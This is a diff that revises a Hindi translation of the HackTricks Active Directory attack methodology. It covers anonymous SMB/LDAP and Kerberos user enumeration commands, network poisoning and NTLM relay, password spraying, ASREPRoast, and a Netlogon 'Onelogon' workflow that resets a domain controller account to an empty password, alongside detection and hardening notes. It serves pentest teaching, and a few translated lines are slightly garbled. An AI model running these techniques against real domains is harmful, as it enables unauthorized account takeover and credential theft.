@@ -1,89 +1,89 @@
-# Active Directory कार्यप्रणाली
+# <span class="translation-source-anchor" id="active-directory-methodology"></span>एक्टिव डायरेक्टरी की कार्यप्रणाली
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## बुनियादी परिचय
+## <span class="translation-source-anchor" id="basic-overview"></span>मूल परिचय
 
-**Active Directory** एक आधारभूत तकनीक है, जो **network administrators** को नेटवर्क के भीतर **domains**, **users** और **objects** को कुशलतापूर्वक बनाने और प्रबंधित करने में सक्षम बनाती है। इसे बड़े पैमाने पर काम करने के लिए बनाया गया है, ताकि बड़ी संख्या में users को प्रबंधनीय **groups** और **subgroups** में व्यवस्थित किया जा सके और विभिन्न स्तरों पर **access rights** नियंत्रित किए जा सकें।
+**एक्टिव डायरेक्टरी** एक बुनियादी तकनीक है, जो **नेटवर्क प्रशासकों** को नेटवर्क के भीतर **डोमेन**, **उपयोगकर्ताओं** और **ऑब्जेक्ट** कुशलतापूर्वक बनाने और प्रबंधित करने में सक्षम बनाती है। इसे बड़े पैमाने पर उपयोग के लिए बनाया गया है, जिससे बड़ी संख्या में उपयोगकर्ताओं को प्रबंधनीय **समूहों** और **उपसमूहों** में व्यवस्थित किया जा सकता है, जबकि विभिन्न स्तरों पर **एक्सेस अधिकारों** को नियंत्रित किया जाता है।
 
-**Active Directory** की संरचना में तीन मुख्य स्तर होते हैं: **domains**, **trees** और **forests**। **Domain** में एक ही database साझा करने वाले objects, जैसे **users** या **devices**, शामिल होते हैं। **Trees** ऐसे domains के समूह होते हैं जो एक साझा संरचना से जुड़े होते हैं, और **forest** कई trees का संग्रह होता है, जो **trust relationships** के ज़रिए आपस में जुड़े होते हैं और संगठनात्मक संरचना का सबसे ऊपरी स्तर बनाते हैं। इनमें से हर स्तर पर विशिष्ट **access** और **communication rights** निर्धारित किए जा सकते हैं।
+**एक्टिव डायरेक्टरी** की संरचना तीन मुख्य स्तरों से बनी है: **डोमेन**, **ट्री** और **फ़ॉरेस्ट**। एक **डोमेन** में ऑब्जेक्ट का एक समूह होता है, जैसे **उपयोगकर्ता** या **डिवाइस**, जो एक साझा डेटाबेस का उपयोग करते हैं। **ट्री** ऐसे डोमेन के समूह होते हैं, जो एक साझा संरचना से जुड़े होते हैं, और **फ़ॉरेस्ट** कई ट्री का संग्रह होता है, जो **विश्वास संबंधों** के ज़रिए आपस में जुड़े होते हैं और संगठनात्मक संरचना का सर्वोच्च स्तर बनाते हैं। इनमें से प्रत्येक स्तर पर विशिष्ट **एक्सेस** और **संचार अधिकार** निर्धारित किए जा सकते हैं।
 
-**Active Directory** की प्रमुख अवधारणाएँ:
+**एक्टिव डायरेक्टरी** की प्रमुख अवधारणाओं में शामिल हैं:
 
-1. **Directory** – इसमें Active Directory objects से जुड़ी सभी जानकारी होती है।
-2. **Object** – Directory की इकाइयों को दर्शाता है, जिनमें **users**, **groups** या **shared folders** शामिल हैं।
-3. **Domain** – Directory objects के लिए एक container है। एक **forest** में कई domains हो सकते हैं, जिनमें से हर एक अपने objects का संग्रह बनाए रखता है।
-4. **Tree** – ऐसे domains का समूह जो एक साझा root domain का इस्तेमाल करते हैं।
-5. **Forest** – Active Directory की संगठनात्मक संरचना का सर्वोच्च स्तर, जिसमें कई trees होते हैं और उनके बीच **trust relationships** होते हैं।
+1. **डायरेक्टरी** – एक्टिव डायरेक्टरी ऑब्जेक्ट से संबंधित सभी जानकारी रखती है।
+2. **ऑब्जेक्ट** – डायरेक्टरी में मौजूद इकाइयों को दर्शाता है, जिनमें **उपयोगकर्ता**, **समूह** या **साझा फ़ोल्डर** शामिल हैं।
+3. **डोमेन** – डायरेक्टरी ऑब्जेक्ट के लिए एक कंटेनर का काम करता है। एक **फ़ॉरेस्ट** में कई डोमेन हो सकते हैं, जिनमें से प्रत्येक अपने ऑब्जेक्ट का संग्रह बनाए रखता है।
+4. **ट्री** – उन डोमेन का समूह जिनका मूल डोमेन एक ही होता है।
+5. **फ़ॉरेस्ट** – एक्टिव डायरेक्टरी की संगठनात्मक संरचना का सर्वोच्च स्तर, जिसमें कई ट्री होते हैं और उनके बीच **विश्वास संबंध** होते हैं।
 
-**Active Directory Domain Services (AD DS)** में ऐसी कई सेवाएँ शामिल हैं जो नेटवर्क में केंद्रीकृत प्रबंधन और संचार के लिए अहम हैं। इन सेवाओं में शामिल हैं:
+**एक्टिव डायरेक्टरी डोमेन सर्विसेज़ (AD DS)** में नेटवर्क के भीतर केंद्रीय प्रबंधन और संचार के लिए ज़रूरी कई सेवाएँ शामिल हैं। इनमें शामिल हैं:
 
-1. **Domain Services** – डेटा संग्रहण को केंद्रीकृत करती है और **users** तथा **domains** के बीच होने वाली गतिविधियों का प्रबंधन करती है, जिसमें **authentication** और **search** की सुविधाएँ भी शामिल हैं।
-2. **Certificate Services** – सुरक्षित **digital certificates** बनाने, वितरित करने और प्रबंधित करने का काम करती है।
-3. **Lightweight Directory Services** – **LDAP protocol** के ज़रिए directory-सक्षम applications को सहायता देती है।
-4. **Directory Federation Services** – एक ही session में कई web applications पर users को authenticate करने के लिए **single-sign-on** की सुविधा देती है।
-5. **Rights Management** – copyright सामग्री के अनधिकृत वितरण और इस्तेमाल को नियंत्रित करके उसकी सुरक्षा में मदद करती है।
-6. **DNS Service** – **domain names** को resolve करने के लिए बेहद ज़रूरी है।
+1. **डोमेन सर्विसेज़** – डेटा संग्रहण को केंद्रीकृत करती हैं और **उपयोगकर्ताओं** तथा **डोमेन** के बीच होने वाली गतिविधियों का प्रबंधन करती हैं, जिनमें **प्रमाणीकरण** और **खोज** की सुविधाएँ शामिल हैं।
+2. **सर्टिफ़िकेट सर्विसेज़** – सुरक्षित **डिजिटल प्रमाणपत्रों** के निर्माण, वितरण और प्रबंधन की देखरेख करती हैं।
+3. **लाइटवेट डायरेक्टरी सर्विसेज़** – **LDAP प्रोटोकॉल** के माध्यम से डायरेक्टरी-सक्षम एप्लिकेशन को सहायता देती हैं।
+4. **डायरेक्टरी फ़ेडरेशन सर्विसेज़** – एक ही सत्र में कई वेब एप्लिकेशन पर उपयोगकर्ताओं को प्रमाणित करने के लिए **एकल साइन-ऑन** की सुविधा देती हैं।
+5. **राइट्स मैनेजमेंट** – कॉपीराइट-सुरक्षित सामग्री के अनधिकृत वितरण और उपयोग को नियंत्रित करके उसकी सुरक्षा में मदद करता है।
+6. **DNS सेवा** – **डोमेन नामों** के रिज़ॉल्यूशन के लिए अत्यंत महत्वपूर्ण है।
 
-अधिक विस्तृत जानकारी के लिए देखें: [**TechTerms - Active Directory की परिभाषा**](https://techterms.com/definition/active_directory)
+अधिक विस्तृत जानकारी के लिए देखें: [**TechTerms - एक्टिव डायरेक्टरी की परिभाषा**](https://techterms.com/definition/active_directory)
 
-### **Kerberos Authentication**
+### <span class="translation-source-anchor" id="kerberos-authentication"></span>**केर्बरोस प्रमाणीकरण**
 
-**AD पर attack** करने का तरीका जानने के लिए, आपको **Kerberos authentication process** को अच्छी तरह **समझना** होगा।\
-[**अगर आपको अभी भी इसका काम करने का तरीका नहीं पता, तो यह पेज पढ़ें।**](kerberos-authentication.md)
+AD पर **हमला करना** सीखने के लिए, आपको **Kerberos प्रमाणीकरण प्रक्रिया** को अच्छी तरह **समझना** होगा।\
+[**अगर आपको अब भी नहीं पता कि यह कैसे काम करता है, तो यह पेज पढ़ें।**](kerberos-authentication.md)
 
-## Cheat Sheet
+## <span class="translation-source-anchor" id="cheat-sheet"></span>चीट शीट
 
-AD को enumerate/exploit करने के लिए कौन-से commands चला सकते हैं, इसका त्वरित अवलोकन पाने के लिए आप [https://wadcoms.github.io/](https://wadcoms.github.io) पर जा सकते हैं।
+आप [https://wadcoms.github.io/](https://wadcoms.github.io) पर बहुत कुछ ले सकते हैं, ताकि AD की गणना/शोषण के लिए चलाए जा सकने वाले कमांडों पर एक त्वरित नज़र डाल सकें।
 
 > [!WARNING]
-> Kerberos communication के लिए आम तौर पर **fully qualified domain name (FQDN)** ज़रूरी होता है, ताकि client सही SPN के लिए ticket प्राप्त कर सके। किसी machine को IP address से access करने पर अक्सर Kerberos के बजाय NTLM का इस्तेमाल होता है।
+> Kerberos संचार के लिए आम तौर पर **पूरी तरह योग्य डोमेन नाम (FQDN)** की आवश्यकता होती है, ताकि क्लाइंट सही SPN के लिए टिकट प्राप्त कर सके। IP पते से किसी मशीन तक पहुँचने पर अक्सर Kerberos के बजाय NTLM का उपयोग होता है।
 
-## Active Directory Recon (बिना creds/sessions के)
+## <span class="translation-source-anchor" id="recon-active-directory-no-credssessions"></span>Active Directory की जाँच (कोई क्रेडेंशियल/सेशन नहीं)
 
-अगर आपको AD environment का access तो है, लेकिन आपके पास credentials/sessions नहीं हैं, तो आप:
+अगर आपको किसी AD परिवेश तक पहुँच मिली है, लेकिन आपके पास कोई क्रेडेंशियल/सेशन नहीं है, तो आप:
 
-- **नेटवर्क का pentest करें:**
-  - नेटवर्क scan करें, machines और खुले ports ढूँढ़ें, फिर उनमें **vulnerabilities exploit** करने या उनसे **credentials extract** करने की कोशिश करें (उदाहरण के लिए, [printers बहुत दिलचस्प targets हो सकते हैं](ad-information-in-printers.md))।
-  - DNS enumerate करने से domain के अहम servers, जैसे web, printers, shares, vpn, media आदि के बारे में जानकारी मिल सकती है।
+- **नेटवर्क का पेनटेस्ट करें:**
+  - नेटवर्क स्कैन करें, मशीनें और खुले पोर्ट खोजें, और उनमें **कमज़ोरियों का शोषण** करने या उनसे **क्रेडेंशियल निकालने** की कोशिश करें (उदाहरण के लिए, [प्रिंटर बहुत दिलचस्प लक्ष्य हो सकते हैं](ad-information-in-printers.md))।
+  - DNS की गणना करने से डोमेन के प्रमुख सर्वरों, जैसे वेब, प्रिंटर, शेयर, VPN, मीडिया आदि के बारे में जानकारी मिल सकती है।
     - `gobuster dns -d domain.local -t 25 -w /opt/Seclist/Discovery/DNS/subdomain-top2000.txt`
-  - इसे कैसे करना है, इस बारे में और जानकारी के लिए सामान्य [**Pentesting Methodology**](../../generic-methodologies-and-resources/pentesting-methodology.md) देखें।
-- **smb services पर null और Guest access जाँचें** (यह Windows के आधुनिक versions पर काम नहीं करेगा):
+  - यह कैसे करना है, इस बारे में अधिक जानकारी के लिए सामान्य [**पेनटेस्टिंग पद्धति**](../../generic-methodologies-and-resources/pentesting-methodology.md) देखें।
+- **SMB सेवाओं पर null और Guest पहुँच की जाँच करें** (यह आधुनिक Windows संस्करणों पर काम नहीं करेगा):
   - `enum4linux -a -u "" -p "" <DC IP> && enum4linux -a -u "guest" -p "" <DC IP>`
   - `smbmap -u "" -p "" -P 445 -H <DC IP> && smbmap -u "guest" -p "" -P 445 -H <DC IP>`
   - `smbclient -U '%' -L //<DC IP> && smbclient -U 'guest%' -L //`
-  - SMB server को enumerate करने के बारे में अधिक विस्तृत मार्गदर्शिका यहाँ मिल सकती है:
+  - SMB सर्वर की गणना कैसे करें, इस बारे में अधिक विस्तृत मार्गदर्शिका यहाँ मिल सकती है:
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-smb/
 {{#endref}}
 
-- **Ldap enumerate करें**
+- **LDAP की गणना करें**
   - `nmap -n -sV --script "ldap* and not brute" -p 389 <DC IP>`
-  - LDAP enumerate करने के बारे में अधिक विस्तृत मार्गदर्शिका यहाँ मिल सकती है (**anonymous access** पर खास ध्यान दें):
+  - LDAP की गणना कैसे करें, इस बारे में अधिक विस्तृत मार्गदर्शिका यहाँ मिल सकती है (**अनाम पहुँच पर विशेष ध्यान दें**):
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-ldap.md
 {{#endref}}
 
-- **नेटवर्क poison करें**
-  - [**Responder के साथ services का impersonation करके**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md) credentials इकट्ठा करें
-  - [**relay attack का दुरुपयोग करके**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) host access करें
-  - [**evil-S के साथ fake UPnP services expose करके**](../../generic-methodologies-and-resources/pentesting-network/spoofing-ssdp-and-upnp-devices.md)[**SDP**](https://medium.com/@nickvangilder/exploiting-multifunction-printers-during-a-penetration-test-engagement-28d3840d8856) credentials इकट्ठा करें
+- **नेटवर्क को पॉइज़न करें**
+  - [**Responder के साथ सेवाओं का रूप धारण करके**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md) क्रेडेंशियल जुटाएँ
+  - [**रिले हमले का दुरुपयोग करके**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) होस्ट तक पहुँचें
+  - **evil-S** के साथ [**नकली UPnP सेवाएँ**](../../generic-methodologies-and-resources/pentesting-network/spoofing-ssdp-and-upnp-devices.md)[**SDP**](https://medium.com/@nickvangilder/exploiting-multifunction-printers-during-a-penetration-test-engagement-28d3840d8856) उजागर करके क्रेडेंशियल जुटाएँ
 - [**OSINT**](https://book.hacktricks.wiki/en/generic-methodologies-and-resources/external-recon-methodology/index.html):
-  - Domain environments के अंदर मौजूद और सार्वजनिक रूप से उपलब्ध internal documents, social media और services (मुख्यतः web) से usernames/names निकालें।
-  - अगर आपको कंपनी के कर्मचारियों के पूरे नाम मिलें, तो आप AD के अलग-अलग **username conventions (**[**यह पढ़ें**](https://activedirectorypro.com/active-directory-user-naming-convention/)) आज़मा सकते हैं। सबसे आम conventions हैं: _NameSurname_, _Name.Surname_, _NamSur_ (हर नाम के 3letters), _Nam.Sur_, _NSurname_, _N.Surname_, _SurnameName_, _Surname.Name_, _SurnameN_, _Surname.N_, 3 _random letters और 3 random numbers_ (abc123)।
+  - डोमेन परिवेश के अंदर मौजूद आंतरिक दस्तावेज़ों, सोशल मीडिया और सेवाओं (मुख्यतः वेब) से, साथ ही सार्वजनिक रूप से उपलब्ध स्रोतों से उपयोगकर्ता नाम/नाम निकालें।
+  - अगर आपको कंपनी के कर्मचारियों के पूरे नाम मिलें, तो आप AD के अलग-अलग **उपयोगकर्ता नाम प्रारूप (**[**यह पढ़ें**](https://activedirectorypro.com/active-directory-user-naming-convention/)) आज़मा सकते हैं। सबसे आम प्रारूप हैं: _नामउपनाम_, _नाम.उपनाम_, _नामउप_ (दोनों के 3 अक्षर), _नाम.उप_, _नाम का पहला अक्षर और उपनाम_, _नाम का पहला अक्षर.उपनाम_, _उपनामनाम_, _उपनाम.नाम_, _उपनाम और नाम का पहला अक्षर_, _उपनाम.नाम का पहला अक्षर_, 3 _यादृच्छिक अक्षर और 3 यादृच्छिक अंक_ (abc123)।
   - Tools:
     - [w0Tx/generate-ad-username](https://github.com/w0Tx/generate-ad-username)
     - [urbanadventurer/username-anarchy](https://github.com/urbanadventurer/username-anarchy)
 
-### User enumeration
+### <span class="translation-source-anchor" id="user-enumeration"></span>उपयोगकर्ता गणना
 
-- **Anonymous SMB/LDAP enum:** [**pentesting SMB**](../../network-services-pentesting/pentesting-smb/index.html) और [**pentesting LDAP**](../../network-services-pentesting/pentesting-ldap.md) पेज देखें।
-- **Kerbrute enum**: जब **invalid username का अनुरोध किया जाता है**, तो server _KRB5KDC_ERR_C_PRINCIPAL_UNKNOWN_ **Kerberos error** code के साथ जवाब देता है, जिससे हम पता लगा सकते हैं कि username invalid था। **Valid usernames** पर जवाब में या तो **TGT in a AS-REP** मिलता है, या error _KRB5KDC_ERR_PREAUTH_REQUIRED_ मिलता है, जो बताता है कि user को pre-authentication करना होगा।
-- **MS-NRPC के विरुद्ध No Authentication**: Domain controllers पर MS-NRPC (Netlogon) interface के विरुद्ध auth-level = 1 (No authentication) का इस्तेमाल करें। यह method MS-NRPC interface से bind करने के बाद `DsrGetDcNameEx2` function को call करता है, ताकि बिना credentials के जाँचा जा सके कि user या computer मौजूद है या नहीं। [NauthNRPC](https://github.com/sud0Ru/NauthNRPC) tool इस तरह की enumeration लागू करता है। यह शोध [यहाँ](https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2024/05/22190247/A-journey-into-forgotten-Null-Session-and-MS-RPC-interfaces.pdf)<sup>[[11]](#references)</sup> मिल सकता है।
+- **अनाम SMB/LDAP गणना:** [**SMB पेनटेस्टिंग**](../../network-services-pentesting/pentesting-smb/index.html) और [**LDAP पेनटेस्टिंग**](../../network-services-pentesting/pentesting-ldap.md) पेज देखें।
+- **Kerbrute गणना**: जब **अमान्य उपयोगकर्ता नाम का अनुरोध किया जाता है** , तो सर्वर **Kerberos त्रुटि** कोड _KRB5KDC_ERR_C_PRINCIPAL_UNKNOWN_ के साथ जवाब देता है, जिससे हम पता लगा सकते हैं कि उपयोगकर्ता नाम अमान्य था। **मान्य उपयोगकर्ता नाम** पर **AS-REP प्रतिक्रिया में TGT** मिल सकता है या त्रुटि _KRB5KDC_ERR_PREAUTH_REQUIRED_ मिल सकती है, जिसका अर्थ है कि उपयोगकर्ता को पूर्व-प्रमाणीकरण करना आवश्यक है।
+- **MS-NRPC के विरुद्ध कोई प्रमाणीकरण नहीं**: डोमेन नियंत्रकों पर MS-NRPC (Netlogon) इंटरफ़ेस के विरुद्ध auth-level = 1 (कोई प्रमाणीकरण नहीं) का उपयोग करना। यह विधि बिना किसी क्रेडेंशियल के यह जाँचने के लिए कि उपयोगकर्ता या कंप्यूटर मौजूद है या नहीं, MS-NRPC इंटरफ़ेस से बाइंड होने के बाद `DsrGetDcNameEx2` फ़ंक्शन को कॉल करती है। [NauthNRPC](https://github.com/sud0Ru/NauthNRPC) टूल इस तरह की गणना लागू करता है। यह शोध [यहाँ](https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2024/05/22190247/A-journey-into-forgotten-Null-Session-and-MS-RPC-interfaces.pdf) उपलब्ध है<sup>[[11]](#references)</sup>
 
 ```bash
 ./kerbrute_linux_amd64 userenum -d lab.ropnop.com --dc 10.10.10.10 usernames.txt #From https://github.com/ropnop/kerbrute/releases
@@ -97,9 +97,9 @@ crackmapexec smb dominio.es  -u '' -p '' --users | awk '{print $4}' | uniq
 python3 nauth.py -t target -u users_file.txt #From https://github.com/sud0Ru/NauthNRPC
 ```
 
-- **OWA (Outlook Web Access) Server**
+- **OWA (Outlook Web Access) सर्वर**
 
-अगर आपको network में इनमें से कोई server मिले, तो आप इसके विरुद्ध **user enumeration** भी कर सकते हैं। उदाहरण के लिए, आप [**MailSniper**](https://github.com/dafthack/MailSniper) tool का उपयोग कर सकते हैं:
+अगर आपको नेटवर्क में इनमें से कोई सर्वर मिला है, तो आप उसके विरुद्ध **उपयोगकर्ता गणना भी कर सकते हैं**। उदाहरण के लिए, आप [**MailSniper**](https://github.com/dafthack/MailSniper) टूल का इस्तेमाल कर सकते हैं:
 
 ```bash
 ipmo C:\Tools\MailSniper\MailSniper.ps1
@@ -114,24 +114,24 @@ Get-GlobalAddressList -ExchHostname [ip] -UserName [domain]\[username] -Password
 ```
 
 > [!WARNING]
-> आप usernames की सूचियाँ [**इस github repo**](https://github.com/danielmiessler/SecLists/tree/master/Usernames/Names) और इस repo ([**statistically-likely-usernames**](https://github.com/insidetrust/statistically-likely-usernames)) में पा सकते हैं।
+> आपको उपयोगकर्ता नामों की सूचियाँ [**इस GitHub रिपॉज़िटरी**](https://github.com/danielmiessler/SecLists/tree/master/Usernames/Names) और इस अन्य रिपॉज़िटरी ([**statistically-likely-usernames**](https://github.com/insidetrust/statistically-likely-usernames)) में मिल सकती हैं।
 >
-> हालांकि, आपके पास कंपनी में काम करने वाले लोगों के **नाम** होने चाहिए, जो आपने इससे पहले किए गए recon step से जुटाए होंगे। नाम और surname का उपयोग करके, संभावित मान्य usernames जनरेट करने के लिए आप [**namemash.py**](https://gist.github.com/superkojiman/11076951) script का उपयोग कर सकते हैं।
+> हालाँकि, इस चरण से पहले की गई रिकॉन प्रक्रिया से आपके पास **कंपनी में काम करने वाले लोगों के नाम** होने चाहिए। उनके नाम और उपनाम का उपयोग करके, आप संभावित मान्य उपयोगकर्ता नाम बनाने के लिए [**namemash.py**](https://gist.github.com/superkojiman/11076951) स्क्रिप्ट इस्तेमाल कर सकते हैं।
 
-### Netlogon vulnerable-channel allow-list का दुरुपयोग (Onelogon)
+### <span class="translation-source-anchor" id="netlogon-vulnerable-channel-allow-list-abuse-onelogon"></span>Netlogon के कमज़ोर चैनल की अनुमति-सूची का दुरुपयोग (Onelogon)
 
-DC पर **Zerologon** patch किए जाने के बाद भी, स्पष्ट रूप से allow-listed accounts **legacy/vulnerable Netlogon secure-channel behavior** के संपर्क में रह सकते हैं। जोखिम वाली configuration है GPO **`Domain controller: Allow vulnerable Netlogon secure channel connections`** या इससे मेल खाने वाली registry value **`HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\VulnerableChannelAllowList`**।
+DC पर **Zerologon** पैच किए जाने के बाद भी, स्पष्ट रूप से अनुमति-सूची में शामिल खाते **पुराने/कमज़ोर Netlogon सुरक्षित-चैनल व्यवहार** के कारण जोखिम में रह सकते हैं। जोखिमपूर्ण कॉन्फ़िगरेशन GPO **`Domain controller: Allow vulnerable Netlogon secure channel connections`** या उससे मेल खाने वाला रजिस्ट्री मान **`HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\VulnerableChannelAllowList`** है।
 
-यह value एक **SDDL security descriptor** है ([Security Descriptors](security-descriptors.md) देखें)। DACL में संबंधित ACE दिए गए किसी भी account या group को target किया जा सकता है। उदाहरण के लिए, `O:BAG:BAD:(A;;RC;;;WD)` प्रभावी रूप से **Everyone** को allow-list करता है।
+यह मान एक **SDDL सुरक्षा डिस्क्रिप्टर** है (देखें [सुरक्षा डिस्क्रिप्टर](security-descriptors.md))। DACL में संबंधित ACE की अनुमति पाने वाले किसी भी खाते या समूह को निशाना बनाया जा सकता है। उदाहरण के लिए, `O:BAG:BAD:(A;;RC;;;WD)` प्रभावी रूप से **सभी को** अनुमति-सूची में शामिल करता है।
 
-व्यावहारिक operator workflow:
+ऑपरेटर के लिए व्यावहारिक कार्यप्रवाह:
 
-1. **SYSVOL/GPO** और **live DC registry**, दोनों की जाँच करके allow-listed principals की पहचान करें।
-2. SDDL में मिले SIDs को वास्तविक AD users/computers से resolve करें और **DC machine accounts**, **trust accounts** तथा अन्य privileged machines को प्राथमिकता दें।
-3. allow-listed account के रूप में बार-बार **MS-NRPC / Netlogon authentication** का प्रयास करें।
-4. सही password का अनुमान लगने के बाद, target account का password reset करने के लिए **Netlogon password-setting** का दुरुपयोग करें (public PoC इसे empty string पर सेट करता है)।<sup>[[9]](#references)[[10]](#references)</sup>
+1. **अनुमति-सूची में शामिल प्रिंसिपल पहचानें**—**SYSVOL/GPO** और **सक्रिय DC रजिस्ट्री**, दोनों की जाँच करें।
+2. SDDL में मिले **SID को वास्तविक AD उपयोगकर्ताओं/कंप्यूटरों से जोड़ें** और **DC मशीन खातों**, **ट्रस्ट खातों** तथा अन्य विशेषाधिकार प्राप्त मशीनों को प्राथमिकता दें।
+3. अनुमति-सूची में शामिल खाते के रूप में बार-बार **MS-NRPC / Netlogon प्रमाणीकरण** का प्रयास करें।
+4. सफल अनुमान के बाद, लक्ष्य खाते का पासवर्ड रीसेट करने के लिए **Netlogon पासवर्ड-सेटिंग** का दुरुपयोग करें (सार्वजनिक PoC इसे खाली स्ट्रिंग पर सेट करता है)।<sup>[[9]](#references)[[10]](#references)</sup>
 
-Public artifact से quick triage / lab examples:
+सार्वजनिक आर्टिफ़ैक्ट से त्वरित ट्रायेज / लैब उदाहरण:
 
 ```bash
 # Enumerate allow-listed accounts (scanner requires privileged registry access on the DC)
@@ -147,60 +147,60 @@ poetry run onelogon --dc-ip <DC_IP> --dc-name <DC_HOSTNAME> --username '<TARGET_
 
 Notes:
 
-- **scanner** उपयोगी है, क्योंकि प्रभावी allow-list **SYSVOL**, **registry**, या दोनों में मौजूद हो सकती है।
-- Exploit path महत्वपूर्ण है, क्योंकि किसी vulnerable account की पहचान हो जाने के बाद इसके लिए **Domain Admin privileges** की आवश्यकता **नहीं** होती।
-- **Domain Controller machine account** जैसे `DC$` को compromise करना विशेष रूप से खतरनाक है, क्योंकि उसका password reset करने से सीधे व्यापक **AD takeover** के रास्ते खुल सकते हैं।
-- **Brute-force की व्यवहार्यता** mode पर निर्भर करती है: सार्वजनिक artifact में meet-in-the-middle तरीका, कोई दूसरा computer account उपलब्ध होने पर **24-bit** brute force, और धीमे **32-bit** variants बताए गए हैं।
+- **स्कैनर** उपयोगी है, क्योंकि प्रभावी अनुमति-सूची **SYSVOL**, **रजिस्ट्री**, या दोनों में हो सकती है।
+- एक बार संवेदनशील खाते की पहचान हो जाने पर, एक्सप्लॉइट का रास्ता अपने आप में महत्वपूर्ण है, क्योंकि इसके लिए **Domain Admin विशेषाधिकारों की आवश्यकता नहीं होती**।
+- `DC$` जैसे **डोमेन कंट्रोलर मशीन खाते** पर नियंत्रण पाना विशेष रूप से खतरनाक है, क्योंकि उसका पासवर्ड रीसेट करने से सीधे **AD पर नियंत्रण पाने** के व्यापक रास्ते खुल सकते हैं।
+- **ब्रूट-फोर्स की व्यवहार्यता** मोड पर निर्भर करती है: सार्वजनिक आर्टिफैक्ट में मीट-इन-द-मिडल तरीका, जब कोई अन्य कंप्यूटर खाता उपलब्ध हो तो **24-बिट** ब्रूट फोर्स, और धीमे **32-बिट** विकल्प बताए गए हैं।
 
-Detection / hardening notes:
+पता लगाने / सुरक्षा मज़बूत करने संबंधी नोट:
 
-- Allow-list policy का audit करें और अस्थायी, स्पष्ट रूप से आवश्यक compatibility exceptions के अलावा बाकी सब हटा दें।
-- DC **System** events **5827/5828/5829/5830/5831** की निगरानी करें, ताकि vulnerable Netlogon connections को deny किए जाने, खोजे जाने या policy के तहत स्पष्ट रूप से allow किए जाने का पता चल सके।
-- `VulnerableChannelAllowList` में मौजूद accounts को तब तक **high-risk** मानें, जब तक legacy dependency हटा न दी जाए।
+- अनुमति-सूची नीति का ऑडिट करें और अस्थायी, स्पष्ट रूप से आवश्यक संगतता अपवादों के अलावा बाकी सभी चीज़ें हटा दें।
+- DC के **System** इवेंट **5827/5828/5829/5830/5831** पर नज़र रखें, ताकि पता चले कि असुरक्षित Netlogon कनेक्शनों को नीति के तहत अस्वीकार किया जा रहा है, खोजा जा रहा है या स्पष्ट रूप से अनुमति दी जा रही है।
+- `VulnerableChannelAllowList` में मौजूद खातों को **उच्च जोखिम वाला** मानें, जब तक पुरानी निर्भरता को हटा नहीं दिया जाता।
 
-### एक या कई usernames की जानकारी होना
+### <span class="translation-source-anchor" id="knowing-one-or-several-usernames"></span>एक या कई उपयोगकर्ता नाम जानना
 
-ठीक है, तो आपको पता है कि आपके पास पहले से एक valid username है, लेकिन कोई password नहीं... फिर यह आज़माएँ:
+ठीक है, तो आपको पता है कि आपके पास पहले से एक मान्य उपयोगकर्ता नाम है, लेकिन पासवर्ड नहीं... फिर यह आज़माएँ:
 
-- [**ASREPRoast**](asreproast.md): अगर किसी user के पास _DONT_REQ_PREAUTH_ attribute **नहीं है**, तो आप उस user के लिए **AS_REP message का अनुरोध** कर सकते हैं, जिसमें user के password के derivation से encrypted कुछ data होगा।
-- [**Password Spraying**](password-spraying.md): चलिए, खोजे गए हर user के साथ सबसे **आम passwords** आज़माते हैं। हो सकता है कोई user कमजोर password इस्तेमाल कर रहा हो (password policy का ध्यान रखें!)।
-  - ध्यान दें कि users के mail servers तक पहुँचने की कोशिश के लिए आप **OWA servers पर भी spray** कर सकते हैं।
+- [**ASREPRoast**](asreproast.md): यदि किसी उपयोगकर्ता के पास _DONT_REQ_PREAUTH_ विशेषता **नहीं है** , तो आप उस उपयोगकर्ता के लिए **AS_REP संदेश का अनुरोध कर सकते हैं** , जिसमें उपयोगकर्ता के पासवर्ड से प्राप्त कुंजी द्वारा एन्क्रिप्ट किया गया कुछ डेटा होगा।
+- [**पासवर्ड स्प्रेइंग**](password-spraying.md): आइए, खोजे गए हर उपयोगकर्ता के लिए सबसे **आम पासवर्ड** आज़माएँ; हो सकता है कि कोई उपयोगकर्ता कमज़ोर पासवर्ड इस्तेमाल कर रहा हो (पासवर्ड नीति! ध्यान में रखें)।
+  - ध्यान दें कि उपयोगकर्ताओं के मेल सर्वर तक पहुँच पाने की कोशिश के लिए आप **OWA सर्वरों पर भी स्प्रे कर सकते हैं**।
 
 
 {{#ref}}
 password-spraying.md
 {{#endref}}
 
-### LLMNR/NBT-NS Poisoning
+### <span class="translation-source-anchor" id="llmnrnbt-ns-poisoning"></span>LLMNR/NBT-NS पॉइज़निंग
 
-आप network के कुछ protocols पर **poisoning** करके crack करने के लिए कुछ challenge **hashes प्राप्त** कर सकते हैं:
+आप नेटवर्क के कुछ प्रोटोकॉल को **पॉइज़न** करके क्रैक करने के लिए कुछ चुनौती **हैश** **प्राप्त** कर सकते हैं: **नेटवर्क**
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md
 {{#endref}}
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay"></span>NTLM रिले
 
-Active Directory enumeration से usernames, email identifiers और naming patterns, संभावित hosts, तथा वे services मिलती हैं जिन्हें authentication के लिए बाध्य किया जा सकता है। इस जानकारी का उपयोग करके व्यवहार्य NTLM [**relay attacks**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) और AD environment में प्रवेश के संभावित रास्तों की पहचान करें।
